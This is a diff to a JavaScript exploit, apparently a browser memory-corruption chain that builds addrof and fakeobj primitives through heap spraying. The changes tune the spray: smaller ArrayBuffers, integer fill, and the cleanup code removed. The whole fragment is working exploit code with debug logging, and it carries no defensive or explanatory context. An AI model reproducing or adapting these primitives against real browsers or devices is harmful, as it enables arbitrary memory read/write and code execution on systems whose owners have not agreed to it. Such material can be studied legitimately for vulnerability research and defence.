@@ -422,15 +422,14 @@ var arw = {
     logger.info('addrof works !!');
 
     // === SSV-BASED FAKEOBJ (from wobkot userland.js — different grooming from core.js) ===
-    var _fakeobj_spray = null;
     function fakeobj(addr) {
       var crafted = new Array(0x10000);
       var spray = new Array(crafted.length - 3);
       var i = 0;
       spray[i++] = BigInt(1);
-      spray[i++] = new ArrayBuffer(0x200000);
-      spray[i++] = new ArrayBuffer(0x200000);
-      for (; i < spray.length; i++) spray[i] = {};
+      spray[i++] = new ArrayBuffer(0x80000);
+      spray[i++] = new ArrayBuffer(0x80000);
+      for (; i < spray.length; i++) spray[i] = i;
       crafted[0] = spray;
       crafted[1] = {};
       crafted[2] = crafted;
@@ -450,7 +449,7 @@ var arw = {
         throw new Error('fakeobj failed !! length=' + corrupted.length);
       }
       history.replaceState(null, '');
-      _fakeobj_spray = spray;
+      spray.length = 0;
       return corrupted[2];
     }
 
@@ -478,11 +477,6 @@ var arw = {
 
     logger.info('Attempting fakeobj...');
     var fake = fakeobj(fake_addr);
-    // release spray ArrayBuffers to free ~4MB
-    if (_fakeobj_spray) {
-      for (var ci = 0; ci < _fakeobj_spray.length; ci++) _fakeobj_spray[ci] = null;
-      _fakeobj_spray = null;
-    }
     logger.debug('fakeobj returned type=' + typeof fake + ' isArray=' + Array.isArray(fake));
 
     var dummy = new Uint32Array(9);
